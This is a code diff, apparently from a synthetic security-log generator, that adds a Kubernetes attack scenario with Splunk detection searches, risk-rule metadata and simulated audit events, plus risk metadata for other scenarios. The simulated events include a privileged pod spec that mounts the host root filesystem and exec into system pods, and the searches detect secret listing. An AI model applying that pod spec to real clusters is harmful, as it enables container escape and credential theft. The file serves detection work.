+    { name: 'Privileged pod created', spl: 'index=kubernetes sourcetype=kube:apiserver:audit verb=create objectRef.resource=pods requestObject.spec.containers{}.securityContext.privileged=true | table _time user.username sourceIPs{} objectRef.namespace objectRef.name' },
+    { name: 'Exec into a pod in kube-system', spl: 'index=kubernetes sourcetype=kube:apiserver:audit verb=create objectRef.subresource=exec objectRef.namespace=kube-system | table _time user.username sourceIPs{} objectRef.name' },
+    { name: 'Secrets listed cluster-wide', spl: 'index=kubernetes sourcetype=kube:apiserver:audit verb=list objectRef.resource=secrets | stats count by user.username, sourceIPs{}' },
+  ],
+  risk: [{ at: 0.3, rule: 'Threat - Kubernetes Privileged Pod Created - Rule', sev: 'high', mitre: ['T1610'], obj: ['user'] }, { at: 0.8, rule: 'Threat - Kubernetes Exec Into System Pod - Rule', sev: 'high', mitre: ['T1611'], obj: ['user', 'system'] }],
+  prep(c) { c.riskUser = c.user; c.riskHost = 'k8s-worker-01'; },
+  build(c, t0) {
+    const ev = []; const h = 'k8s-worker-01'; let t = t0 + 5000; const who = `${c.user}@company.com`;
+    const k = (tt, verb, res, ns, name, code, sub, reqObj) => ev.push(c.ev('kube:apiserver:audit', h, tt, JSON.stringify({ kind: 'Event', apiVersion: 'audit.k8s.io/v1', level: 'RequestResponse', auditID: c.uuid(), stage: 'ResponseComplete', requestURI: `/api/v1/namespaces/${ns}/${res}${name ? '/' + name : ''}${sub ? '/' + sub : ''}`, verb, user: { username: who, groups: ['system:authenticated', 'dev-team'] }, sourceIPs: [c.wsIp], userAgent: 'kubectl/v1.29.0', objectRef: Object.assign({ resource: res, namespace: ns, apiVersion: 'v1' }, name ? { name } : {}, sub ? { subresource: sub } : {}), responseStatus: { code }, requestReceivedTimestamp: iso(tt), stageTimestamp: iso(tt + 40), requestObject: reqObj || undefined })));
+    k(t, 'create', 'pods', 'default', 'debug-shell', 201, null, { kind: 'Pod', spec: { hostPID: true, hostNetwork: true, containers: [{ name: 'sh', image: 'alpine', command: ['sleep', '86400'], securityContext: { privileged: true }, volumeMounts: [{ name: 'host', mountPath: '/host' }] }], volumes: [{ name: 'host', hostPath: { path: '/' } }] } });
+    t += 45000; k(t, 'create', 'pods', 'default', 'debug-shell', 101, 'exec', null);
+    t += 60000; k(t, 'list', 'secrets', 'kube-system', null, 200, null, null);
+    t += 25000; k(t, 'list', 'secrets', 'default', null, 200, null, null);
+    t += 40000; k(t, 'create', 'pods', 'kube-system', 'coredns-5d78c9869d-x7k2p', 101, 'exec', null);
+    t += 30000; k(t, 'get', 'secrets', 'kube-system', 'bootstrap-token-abcdef', 200, null, null);
+    return ev;
+  },
+});
+
+
+// Risk-based-alerting metadata for the original scenarios: which rules "fire", when (fraction of the scenario), on whom.
+const R = (at, rule, sev, mitre, obj) => ({ at, rule, sev, mitre, obj });
+const EXTRA = {
+  ssh_bruteforce: { prep(c) { c.riskUser = 'root'; c.riskHost = c.linuxHost; }, risk: [R(0.5, 'Threat - Linux SSH Brute Force - Rule', 'medium', ['T1110.001'], ['system']), R(0.8, 'Threat - Successful Root SSH Login After Failures - Rule', 'high', ['T1078', 'T1110.001'], ['user', 'system']), R(0.95, 'Threat - Tool Download Via Root Shell - Rule', 'high', ['T1105'], ['system'])] },
+  rdp_bruteforce_persistence: { prep(c) { c.riskUser = c.user; c.riskHost = c.server; }, risk: [R(0.2, 'Threat - Windows RDP Brute Force - Rule', 'medium', ['T1110.003'], ['system']), R(0.5, 'Threat - Successful RDP After Failed Logons - Rule', 'high', ['T1021.001'], ['user', 'system']), R(0.6, 'Threat - Encoded PowerShell Execution - Rule', 'high', ['T1059.001'], ['user', 'system']), R(0.75, 'Threat - New Local Admin Account Created - Rule', 'critical', ['T1136.001'], ['user', 'system']), R(0.95, 'Threat - Scheduled Task Persistence - Rule', 'medium', ['T1053.005'], ['system'])] },
+  c2_beaconing: { prep(c) { c.riskUser = c.user; c.riskHost = c.workstation; }, risk: [R(0.05, 'Threat - Suspicious Binary In Public Folder - Rule', 'medium', ['T1036'], ['user', 'system']), R(0.3, 'Threat - DGA-Like NXDOMAIN Burst - Rule', 'medium', ['T1568.002'], ['system']), R(0.9, 'Threat - Periodic Beaconing To Rare Domain - Rule', 'high', ['T1071.001'], ['system'])] },
+  data_exfiltration: { prep(c) { c.riskUser = c.user; c.riskHost = c.workstation; }, risk: [R(0.4, 'Threat - Mass SharePoint File Download - Rule', 'high', ['T1530'], ['user']), R(0.6, 'Threat - Password-Protected Archive Created - Rule', 'medium', ['T1560.001'], ['user', 'system']), R(0.9, 'Threat - Large Upload To File-Sharing Site - Rule', 'high', ['T1567.002'], ['user', 'system'])] },
+  cloud_account_takeover: { prep(c) { c.riskUser = c.user; c.riskHost = c.workstation; }, risk: [R(0.2, 'Threat - Okta Password Spray - Rule', 'medium', ['T1110.003'], ['user']), R(0.4, 'Threat - Login From New Country After Failures - Rule', 'high', ['T1078.004'], ['user']), R(0.5, 'Threat - MFA Factor Deactivated - Rule', 'high', ['T1556.006'], ['user']), R(0.6, 'Threat - External Mail Forwarding Rule - Rule', 'high', ['T1114.003'], ['user']), R(0.8, 'Threat - AWS Admin Policy Attached - Rule', 'critical', ['T1098'], ['user']), R(0.9, 'Threat - AWS CloudTrail Logging Stopped - Rule', 'critical', ['T1562.008'], ['user'])] },
+  web_attack_webshell: { prep(c) { c.riskUser = 'www-data'; c.riskHost = 'web-prod-01'; }, risk: [R(0.2, 'Threat - Web Scanner 404 Burst - Rule', 'low', ['T1595'], ['system']), R(0.5, 'Threat - SQL Injection Attempts - Rule', 'medium', ['T1190'], ['system']), R(0.75, 'Threat - Webshell Upload And Access - Rule', 'critical', ['T1505.003'], ['system']), R(0.95, 'Threat - Web Server User Spawning Shell Commands - Rule', 'high', ['T1059.004'], ['user', 'system'])] },
+  ransomware: { prep(c) { c.riskUser = c.adminUser; c.riskHost = c.server; }, risk: [R(0.1, 'Threat - PsExec Service Installed - Rule', 'medium', ['T1569.002'], ['system']), R(0.4, 'Threat - Shadow Copy And Backup Deletion - Rule', 'critical', ['T1490'], ['user', 'system']), R(0.7, 'Threat - Mass File Encryption Activity - Rule', 'critical', ['T1486'], ['system']), R(0.95, 'Threat - Defender Ransomware Alert - Rule', 'critical', ['T1486'], ['system'])] },
+};
+for (const s of SCENARIOS) { const e = EXTRA[s.name]; if (e) { if (e.prep) s.prep = e.prep; s.risk = e.risk; } }
+
 // ---------------------------------------------------------------- public API
 function list() { return SCENARIOS.map(({ name, title, mitre, durationMs }) => ({ name, title, mitre, durationMs })); }
 function get(name) { return SCENARIOS.find((s) => s.name === name); }
@@ -344,7 +600,9 @@ function build(name, opts = {}) {
   const end = opts.endMs != null ? opts.endMs : Date.now();
   const ctx = makeCtx({ seed: opts.seed, index: opts.index });
   const t0 = end - s.durationMs;
+  if (s.prep) s.prep(ctx);
   const events = s.build(ctx, t0).filter((e) => e.time * 1000 <= end + 1000);
+  if (opts.risk) for (const re of require('./risk').riskEvents(ctx, s, t0)) events.push(re);
   events.sort((a, b) => a.time - b.time);
   return { scenario: s, events, ctx };
 }
